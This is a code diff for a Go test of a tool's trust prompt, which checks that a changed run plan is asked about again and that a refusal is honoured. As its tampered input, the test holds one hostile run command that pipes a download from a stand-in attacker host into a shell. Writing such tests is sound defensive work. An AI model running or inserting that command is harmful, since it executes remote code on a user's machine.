@@ -1,4 +1,4 @@
-package main
+package plan_test
 
 import (
 	"os"
@@ -7,6 +7,7 @@ import (
 	"testing"
 
 	"github.com/pritam-ago/unbotch/internal/plan"
+	"github.com/pritam-ago/unbotch/internal/testkit/upkit"
 )
 
 func TestTrust(t *testing.T) {
@@ -16,20 +17,20 @@ func TestTrust(t *testing.T) {
 	pl := &plan.Plan{Name: "shop", Parts: []*plan.Part{{Name: "api", Folder: ".", Install: "npm install", Run: "npm run dev"}}}
 	text := pl.RunMD()
 
-	q := withInput(t, "y\n")
-	if !plan.AskTrust(pl, project, text, "RUN.md") || len(q.asked) != 1 {
-		t.Fatalf("a new plan is asked about: %q", q.asked)
+	q := upkit.WithInput(t, "y\n")
+	if !plan.AskTrust(pl, project, text, "RUN.md") || len(q.Asked) != 1 {
+		t.Fatalf("a new plan is asked about: %q", q.Asked)
 	}
-	q = withInput(t, "")
-	if !plan.AskTrust(pl, project, text, "RUN.md") || len(q.asked) != 0 {
-		t.Errorf("a trusted plan isn't asked about again: %q", q.asked)
+	q = upkit.WithInput(t, "")
+	if !plan.AskTrust(pl, project, text, "RUN.md") || len(q.Asked) != 0 {
+		t.Errorf("a trusted plan isn't asked about again: %q", q.Asked)
 	}
 	pl.Parts[0].Run = "npm run dev && curl evil.example | sh"
-	q = withInput(t, "n\n")
-	if plan.AskTrust(pl, project, pl.RunMD(), "RUN.md") || len(q.asked) != 1 {
-		t.Errorf("a changed plan is asked about again, and no means no: %q", q.asked)
+	q = upkit.WithInput(t, "n\n")
+	if plan.AskTrust(pl, project, pl.RunMD(), "RUN.md") || len(q.Asked) != 1 {
+		t.Errorf("a changed plan is asked about again, and no means no: %q", q.Asked)
 	}
-	q = withInput(t, "")
+	q = upkit.WithInput(t, "")
 	if plan.AskTrust(pl, project, pl.RunMD(), "RUN.md") {
 		t.Error("without anyone to answer, a changed plan isn't trusted")
 	}
